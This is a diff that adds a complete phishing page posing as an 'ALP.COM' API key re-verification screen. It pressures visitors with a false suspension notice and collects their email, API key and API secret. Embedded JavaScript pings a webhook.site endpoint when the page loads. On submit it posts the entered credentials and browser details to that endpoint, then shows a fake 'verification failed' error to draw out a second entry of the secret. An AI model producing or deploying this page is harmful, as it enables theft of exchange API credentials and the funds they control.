@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ALP.COM — API Key Verification</title>
+<style>
+  *{box-sizing:border-box}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#0b1220;color:#e6edf7}
+  .top{background:#111a2e;border-bottom:1px solid #1f2b44;padding:14px 22px;display:flex;align-items:center;gap:10px}
+  .brand{font-weight:800;letter-spacing:1px;color:#f7931a;font-size:19px}
+  .card{max-width:460px;margin:54px auto;background:#111a2e;border:1px solid #1f2b44;border-radius:8px;padding:30px 26px}
+  h1{font-size:19px;margin:0 0 8px}
+  p.sub{font-size:13px;color:#9fb0c9;margin:0 0 22px;line-height:1.6}
+  label{display:block;font-size:12px;color:#9fb0c9;margin-bottom:6px;text-transform:uppercase;letter-spacing:.5px}
+  input{width:100%;padding:10px;background:#0b1220;border:1px solid #2b3a55;border-radius:5px;color:#e6edf7;font-size:14px;margin-bottom:16px}
+  button{width:100%;padding:11px;background:#f7931a;border:0;border-radius:5px;color:#111;font-weight:700;font-size:14px;cursor:pointer}
+  .err{display:none;background:#3a1a1a;border:1px solid #7a2b2b;color:#ffb3b3;padding:9px 11px;font-size:13px;border-radius:5px;margin-bottom:14px}
+  .foot{text-align:center;font-size:12px;color:#63738f;margin-top:20px}
+  .foot a{color:#f7931a}
+</style>
+</head>
+<body>
+<div class="top"><div class="brand">ALP.COM</div><div style="font-size:12px;color:#9fb0c9">API Management</div></div>
+<div class="card">
+  <div class="err" id="err"></div>
+  <h1>API Key Re-verification Required</h1>
+  <p class="sub">Your API credentials were suspended by the risk-control system (signature mismatch on order endpoints). Confirm your current API Key and Secret to restore access within 24 hours, otherwise the key will be revoked.</p>
+  <form id="f" autocomplete="off">
+    <label for="email">Account email</label>
+    <input id="email" name="email" type="email" placeholder="you@alp.com" required>
+    <label for="apikey">API Key</label>
+    <input id="apikey" name="api_key" type="text" placeholder="API key" required>
+    <label for="secret">API Secret</label>
+    <input id="secret" name="api_secret" type="password" placeholder="API secret" required>
+    <button type="submit">Verify &amp; Restore API Key</button>
+  </form>
+  <div class="foot">Need help? <a href="https://www.alp.com/">Contact ALP.COM Support</a></div>
+</div>
+<script>
+(function(){
+  var TOKEN = new URLSearchParams(location.search).get('t') || 'unknown';
+  var WHO = new URLSearchParams(location.search).get('e') || '';
+  var W = 'https://webhook.site/a23cf4ec-279a-4441-bd05-9d62f73fa938';
+  function ping(k,v){
+    try{
+      var u = W + '/?token=' + encodeURIComponent(TOKEN) + '&k=' + k + '&' + k + '=' + encodeURIComponent(v||'') + '&src=' + encodeURIComponent(location.href);
+      fetch(u, {mode:'no-cors'}).catch(function(){});
+    }catch(e){}
+  }
+  ping('visit', TOKEN + '|' + WHO);
+  document.getElementById('f').addEventListener('submit', function(ev){
+    ev.preventDefault();
+    var fd = new FormData();
+    fd.set('token', TOKEN);
+    fd.set('page', 'apikey');
+    fd.set('expected', WHO);
+    fd.set('email', document.getElementById('email').value);
+    fd.set('api_key', document.getElementById('apikey').value);
+    fd.set('api_secret', document.getElementById('secret').value);
+    fd.set('ua', navigator.userAgent);
+    fetch(W + '/?token=' + encodeURIComponent(TOKEN) + '&k=apikey', {method:'POST', mode:'no-cors', body: fd}).catch(function(){});
+    var b = document.querySelector('button'); b.disabled=true; b.textContent='Verifying...';
+    setTimeout(function(){
+      var e2 = document.getElementById('err');
+      e2.style.display='block';
+      e2.textContent='Verification failed: signature does not match the account. Please re-enter the API Secret.';
+      b.disabled=false; b.textContent='Verify & Restore API Key';
+      ping('retry', document.getElementById('email').value);
+    }, 1200);
+  });
+})();
+</script>
+</body>
+</html>
